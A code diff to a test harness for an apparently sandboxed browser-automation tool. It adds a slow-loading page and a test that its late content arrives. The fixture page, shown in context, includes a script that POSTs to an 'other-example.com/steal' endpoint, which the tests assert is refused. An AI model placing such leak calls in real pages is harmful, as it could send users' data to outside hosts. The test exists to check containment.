@@ -5,6 +5,7 @@ import subprocess
 import sys
 import tempfile
 import threading
+import time
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 
@@ -17,7 +18,7 @@ HOME = """<title>Parcel desk</title><link rel=stylesheet href="https://cdn.asset
 <label>Password <input type=password id=p></label><label>Card number <input autocomplete=cc-number id=c></label>
 <button id=save onclick="fetch('https://api.parcel-example.org/save',{method:'POST',body:n.value}).then(r=>r.text()).then(t=>s.textContent=t)">Save note</button>
 <output id=s aria-label=State>Idle</output><p id=probe aria-label=Probe></p>
-<a href="https://other-example.com/">Leave</a><a href="/two">Second</a><a href="/away">Redirect out</a><a href="/asset-host">Redirect to assets</a>
+<a href="https://other-example.com/">Leave</a><a href="/two">Second</a><a href="/slow">Slow page</a><a href="/away">Redirect out</a><a href="/asset-host">Redirect to assets</a>
 <iframe src="https://other-example.com/frame"></iframe>
 <script>const log=[];const add=t=>{log.push(t);probe.textContent=log.sort().join(' ')};
 fetch('https://other-example.com/steal',{method:'POST',body:'x',mode:'no-cors'}).then(()=>add('LEAK-post')).catch(()=>add('post-refused'));
@@ -50,6 +51,18 @@ class Site(BaseHTTPRequestHandler):
             return self.reply(200, b"<title>elsewhere</title>foreign")
         if self.path == "/":
             return self.reply(200, HOME.encode(), **{"Set-Cookie": "visit=1"})
+        if self.path == "/slow":
+            # The head arrives at once and the content much later, as on a slow network.
+            parts = [b"<title>Slow</title>" + b" " * 2048, b"<h1>Arrived at last</h1>"]
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html")
+            self.send_header("Content-Length", str(sum(map(len, parts))))
+            self.end_headers()
+            for part in parts:
+                time.sleep(0.7)
+                self.wfile.write(part)
+                self.wfile.flush()
+            return None
         if self.path in ("/away", "/asset-host"):
             return self.reply(302, Location="https://other-example.com/" if self.path == "/away" else "https://cdn.assets-example.net/")
         self.reply(200, b"<title>Two</title><h1>Second page</h1>")
@@ -127,6 +140,11 @@ def main():
                 assert text["Probe"] == "get-refused local-refused post-refused private-refused", text["Probe"]
                 outcome = step(run, type="press", id=controls["Second"]["selector"])
                 assert outcome["url"] == home + "/two", outcome
+            with session() as run:
+                step(run, type="navigate", url=home + "/", expected_title="")
+                controls = {c["label"]: c for c in step(run, type="inspect_controls", terms=[])["controls"]}
+                outcome = step(run, type="press", id=controls["Slow page"]["selector"])
+                assert "Arrived at last" in outcome["added"], outcome
             assert not [entry for entry in seen if entry[1] == "other-example.com"], "another origin was reached"
             assert ("POST", "api.parcel-example.org", "/save", "amber 9") in seen
             for link in ("Leave", "Redirect out", "Redirect to assets"):
